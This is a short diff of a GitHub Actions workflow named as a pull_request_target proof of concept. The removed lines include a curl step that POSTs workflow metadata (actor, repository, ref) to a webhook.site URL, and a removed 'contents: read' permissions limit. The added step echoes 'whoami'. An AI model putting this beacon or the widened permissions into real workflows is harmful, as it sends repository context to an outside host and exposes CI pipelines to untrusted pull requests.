@@ -3,24 +3,8 @@ name: pull_request_target_poc
 on:
   pull_request_target:
 
-permissions:
-  contents: read
-
 jobs:
   poc:
     runs-on: ubuntu-latest
     steps:
-      - name: Checkout repository
-        uses: actions/checkout@v3
-
-      - name: Prove execution context
-        run: |
-          curl -s -X POST https://webhook.site/b2742a99-b62e-4b05-8541-3c40ba9da57b \
-            -H "Content-Type: application/json" \
-            -d "{
-              \"event\": \"${GITHUB_EVENT_NAME}\",
-              \"actor\": \"${GITHUB_ACTOR}\",
-              \"repository\": \"${GITHUB_REPOSITORY}\",
-              \"workflow\": \"${GITHUB_WORKFLOW}\",
-              \"ref\": \"${GITHUB_REF}\"
-            }"
+      - run: echo whoami
